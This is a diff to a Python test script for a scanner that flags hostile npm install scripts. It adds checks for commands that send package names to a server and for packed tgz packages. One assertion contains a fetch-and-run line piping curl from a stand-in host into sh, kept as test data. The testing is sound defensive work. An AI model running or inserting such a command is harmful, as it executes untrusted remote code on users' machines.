@@ -2,7 +2,7 @@ import json
 import os
 import sys
 
-from cases import CASES, TOO_MUCH
+from cases import CASES, TGZ_CASES, TOO_MUCH
 
 HERE = os.path.dirname(os.path.abspath(__file__))
 failed = 0
@@ -17,10 +17,10 @@ def check(ok, what, detail=""):
         print("     ", str(detail)[:1500])
 
 
-def load(run):
+def load(run, cases=CASES):
     """Returns the reports of one run by case, without their times."""
     reports = {}
-    for case in CASES:
+    for case in cases:
         with open(os.path.join(HERE, "reports", run, case + "@1.0.0.json"), encoding="utf-8") as f:
             reports[case] = json.load(f)
         del reports[case]["seconds"]
@@ -51,6 +51,15 @@ def check_model(off, on, model, both):
         check(model[case]["script_model"]["score"] is None and both[case]["script_model"]["keywords"] is True
               and both[case]["script_model"]["text"].strip() in "curl -s https://x.invalid/a | sh",
               case + ": tracing brings the command to the model")
+    for case in ("names_sent", "names_sent_after_hash"):
+        check(all(run[case]["flagged"] is True and run[case]["script_model"]["flagged"] is True for run in (model, both)),
+              case + ": the model flags a command that sends names to a server")
+    for case in ("names_sent_in_shell_file", "names_sent_in_npm_run", "names_sent_after_zero_byte"):
+        check(model[case]["flagged"] is False and both[case]["flagged"] is True and both[case]["script_model"]["flagged"] is True,
+              case + ": flagged with both switches on, as a new installation has them, and not without tracing",
+              both[case]["script_model"])
+    check(all(run["command_without_https"]["flagged"] is False for run in (off, on, model, both)),
+          "command_without_https: neither the keyword rule nor the model knows it")
     check(all(model[c]["script_model"] == both[c]["script_model"] for c in ("command_without_https", "plain", "copy_as_js")),
           "a script's own commands get the same score with and without tracing")
     check(model["copy_as_js"]["script_model"]["score"] is None and "text" not in model["copy_as_js"]["script_model"],
@@ -66,6 +75,11 @@ def main():
             check(got == items, case + ": what is started", {"want": items, "got": got})
             flagged = any(i.get("flagged") for i in items)
             check(on[case]["install_trace"]["flagged"] == flagged, case + ": verdict of the rule on started files")
+
+    packed = load("tgz_on", TGZ_CASES)
+    for case, (_, items) in TGZ_CASES.items():
+        got = packed[case]["install_trace"]["items"]
+        check(got == items and packed[case]["flagged"] is True, case + ": what is started", {"want": items, "got": got})
 
     a, b = on["copy_as_js"], on["copy_renamed"]
     check(a["flagged"] is True and b["flagged"] is True, "a copy of a reference is flagged under any name")
@@ -90,7 +104,7 @@ def main():
                  "three_steps"):
         check(on[case]["flagged"] is False, case + ": not flagged")
 
-    for case, count in (("many_items", 2000), ("many_scripts", 101), ("many_commands", 2)):
+    for case, count in (("many_items", 501), ("many_scripts", 101), ("many_commands", 2)):
         items = on[case]["install_trace"]["items"]
         check(items[-1] == {"name": "", "kind": "unread", "reason": TOO_MUCH} and len(items) == count,
               case + ": stops in time and the report says so", (len(items), items[-1]))
